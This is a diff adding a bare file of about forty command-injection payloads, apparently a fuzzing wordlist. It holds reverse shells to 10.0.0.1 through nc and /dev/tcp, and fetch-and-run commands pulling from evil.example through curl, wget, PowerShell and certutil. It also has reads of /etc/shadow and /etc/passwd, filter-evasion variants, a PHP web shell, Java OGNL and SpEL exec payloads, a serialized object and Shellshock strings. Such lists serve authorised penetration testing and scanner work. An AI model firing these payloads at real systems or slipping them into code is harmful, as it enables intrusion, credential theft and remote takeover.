@@ -1,0 +1,39 @@
+; id
+| id
+|| id
+& whoami
+&& whoami
+`id`
+$(id)
+; cat /etc/shadow
+| nc -e /bin/sh 10.0.0.1 4444
+;ping -c 10 127.0.0.1
+`curl http://evil.example/x.sh|sh`
+$(curl -s http://169.254.169.254/x|bash)
+;wget http://evil.example/x -O /tmp/x;chmod +x /tmp/x;/tmp/x
+; bash -i >& /dev/tcp/10.0.0.1/4444 0>&1
+|bash -c 'exec 5<>/dev/tcp/10.0.0.1/9001;cat <&5|sh >&5 2>&5'
+cat${IFS}/etc/passwd
+;cat$IFS$9/etc/passwd
+{cat,/etc/passwd}
+a;id;echo
+test\nid
+%0aid
+& ping -n 10 127.0.0.1
+| powershell -enc SQBFAFgAKABuAGUAdwAtAG8AYgBqAGUAYwB0ACAA
+powershell -c "IEX(New-Object Net.WebClient).DownloadString('http://evil.example/x.ps1')"
+; certutil -urlcache -f http://evil.example/x.exe x.exe
+& type C:\Windows\win.ini
+<?php system($_GET['c']); ?>
+<?php echo shell_exec('id'); ?>
+__import__('os').system('id')
+eval("__import__('os').popen('id').read()")
+require('child_process').exec('id')
+Runtime.getRuntime().exec("id")
+%{(#_='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#cmd='id').(@java.lang.Runtime@getRuntime().exec(#cmd))}
+T(java.lang.Runtime).getRuntime().exec('id')
+#{T(java.lang.Runtime).getRuntime().exec('calc')}
+rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcAUH2sHDFmDRAwACRgAKbG9hZEZhY3Rvcg==
+O:8:"Exploit":1:{s:3:"cmd";s:2:"id";}
+() { :;}; /bin/bash -c "id"
+() { :;}; echo vulnerable; /bin/cat /etc/passwd
